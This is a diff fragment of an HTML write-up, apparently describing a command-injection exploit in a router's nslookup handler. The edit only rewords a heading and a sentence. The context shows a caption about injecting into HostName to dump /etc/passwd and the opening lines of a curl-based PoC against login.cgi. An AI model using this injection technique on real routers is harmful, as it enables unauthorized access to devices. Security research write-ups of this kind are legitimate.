@@ -98,8 +98,8 @@
         <figure class="img-block">
           <img src="../assets/images/router_burp.png" alt="Burp Repeater request injecting HostName and response showing the /etc/passwd output" loading="lazy">
         </figure>
-        <h2>The one-request lag</h2>
-        <p>The handler has a small quirk. The response to the request that triggers the command does not contain the new output. The next request to the same endpoint returns the previous command's output in <code>NslookupResult</code>. The flow is: send the payload, then send a read request and parse the result.</p>
+        <h2>A delay in the command output</h2>
+        <p>The handler has a small issue. The response to the request that triggers the command does not contain the new output. The next request to the same endpoint returns the previous command's output in <code>NslookupResult</code>. The flow is: send the payload, then send a read request and parse the result.</p>
         <p>Here is the working sequence from the PoC:</p>
         <pre class="term"><code>B64=$(printf '&lt;admin-password&gt;' | base64)
 curl -s --http0.9 -X POST http://192.168.1.1/login.cgi \
